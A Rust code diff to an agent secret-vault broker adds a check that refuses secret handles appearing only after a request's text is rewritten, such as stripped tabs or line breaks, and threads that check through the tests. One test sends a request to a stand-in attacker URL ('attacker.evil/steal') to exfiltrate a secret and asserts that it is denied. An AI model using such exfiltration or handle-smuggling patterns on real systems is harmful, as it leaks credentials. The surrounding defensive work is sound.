@@ -114,6 +114,12 @@ pub enum AgentVaultError {
     SecretNotFound(String),
     #[error("secret '{0}' is revoked")]
     SecretRevoked(String),
+    #[error(
+        "secret '{0}' is not written in the request: it only appears once the text is changed \
+         (a session marker, tab or line break taken out, or what an answer sent), so nothing \
+         was sent"
+    )]
+    NotWritten(String),
     #[error("access bundle denied secret '{0}': {1}")]
     BindingDenied(String, String),
     #[error("vault decryption error for secret '{0}'")]
@@ -971,7 +977,24 @@ impl AgentVaultBroker {
         body: &[u8],
         policy: &ScopePolicy,
         bus: Option<&EventBus>,
+        written: &WrittenHandles,
     ) -> Result<InjectedHttpRequest, AgentVaultError> {
+        // What `Url` reads is what goes on the wire: it drops tabs and line breaks.
+        let mut sent = WrittenHandles::of(url_str, headers, body);
+        if url_str.contains('{')
+            && let Ok(parsed) = Url::parse(url_str)
+        {
+            collect_handles(parsed.as_str(), &mut sent.url);
+        }
+        for (now, typed) in [
+            (&sent.url, &written.url),
+            (&sent.headers, &written.headers),
+            (&sent.body, &written.body),
+        ] {
+            if let Some(handle) = now.difference(typed).next() {
+                return Err(AgentVaultError::NotWritten(handle.clone()));
+            }
+        }
         let mut handles = BTreeSet::new();
         collect_handles(url_str, &mut handles);
         for (_, v) in headers.iter() {
@@ -1348,6 +1371,51 @@ struct AuditTarget<'a> {
     path: &'a str,
 }
 
+/// The handles a send may fill: those written in the request as it was asked for, before
+/// anything takes text out of it or rewrites it, and those a rule, hook or edit of the
+/// person's own adds. [`AgentVaultBroker::inject_http_request`] refuses any other.
+#[derive(Debug, Clone, Default)]
+pub struct WrittenHandles {
+    url: BTreeSet<String>,
+    headers: BTreeSet<String>,
+    body: BTreeSet<String>,
+}
+
+impl WrittenHandles {
+    #[must_use]
+    pub fn of(url: &str, headers: &HeaderList, body: &[u8]) -> Self {
+        let mut written = Self::default();
+        collect_handles(url, &mut written.url);
+        for (_, value) in headers.iter() {
+            collect_handles(value, &mut written.headers);
+        }
+        collect_handles(&String::from_utf8_lossy(body), &mut written.body);
+        written
+    }
+
+    /// A header or cookie value a rule of the person's puts on the request.
+    pub fn add_header(&mut self, value: &str) {
+        collect_handles(value, &mut self.headers);
+    }
+
+    /// What a rule, hook or edit of the person's added: what `after` holds and `before`, the
+    /// same request as it was given to it, does not.
+    pub fn add_changes(&mut self, before: &Self, after: &Self) {
+        self.url.extend(after.url.difference(&before.url).cloned());
+        self.headers
+            .extend(after.headers.difference(&before.headers).cloned());
+        self.body
+            .extend(after.body.difference(&before.body).cloned());
+    }
+
+    /// For a request whose address an answer chose: none of its handles are the person's.
+    #[must_use]
+    pub fn without_url(mut self) -> Self {
+        self.url.clear();
+        self
+    }
+}
+
 /// Extract all `{{vault:<key>}}` handles present in `text`.
 #[must_use]
 pub fn extract_vault_handles(text: &str) -> Vec<String> {
@@ -1499,6 +1567,7 @@ mod tests {
                     b"",
                     &policy,
                     None,
+                    &WrittenHandles::of("http://127.0.0.1:3000/", &unnamed, b""),
                 )
                 .is_err()
         );
@@ -1514,6 +1583,7 @@ mod tests {
                 body.as_bytes(),
                 &policy,
                 None,
+                &WrittenHandles::of(url, &headers, body.as_bytes()),
             )
         };
 
@@ -1556,6 +1626,7 @@ mod tests {
                 b"",
                 &policy,
                 None,
+                &WrittenHandles::of("http://127.0.0.1:3000/", &headers, b""),
             )
         };
         assert!(matches!(
@@ -1658,6 +1729,7 @@ mod tests {
             b"",
             &policy,
             Some(&bus),
+            &WrittenHandles::of("http://attacker.evil/steal", &hdrs, b""),
         );
         assert!(matches!(exfil, Err(AgentVaultError::BindingDenied(_, _))));
 
@@ -1670,6 +1742,7 @@ mod tests {
             b"",
             &policy,
             Some(&bus),
+            &WrittenHandles::of("http://127.0.0.1:3000/api/invoices/101", &hdrs, b""),
         );
         assert!(matches!(
             bad_method,
@@ -1706,6 +1779,7 @@ mod tests {
             b"",
             &policy,
             Some(&bus),
+            &WrittenHandles::of("http://127.0.0.1:3000/api/invoices/101", &hdrs, b""),
         )?;
         assert_eq!(
             injected.headers.get("Authorization"),
@@ -1745,6 +1819,11 @@ mod tests {
             b"body={{vault:Prod/Api/Key}}",
             &policy,
             None,
+            &WrittenHandles::of(
+                "http://127.0.0.1:3000/api/data?token={{vault:PROD/api/KEY}}",
+                &hdrs,
+                b"body={{vault:Prod/Api/Key}}",
+            ),
         )?;
 
         assert_eq!(
@@ -1856,6 +1935,7 @@ mod tests {
                 b"",
                 &policy,
                 None,
+                &WrittenHandles::of("http://127.0.0.1:3000/", &headers, b""),
             )?;
             let echo = format!(r#"{{"you_sent":"{TOKEN}"}}"#);
             assert!(
@@ -1916,6 +1996,7 @@ mod tests {
                 b"",
                 &policy,
                 None,
+                &WrittenHandles::of("http://127.0.0.1:3000/", &headers, b""),
             )
         };
         assert!(send(&second).is_err());
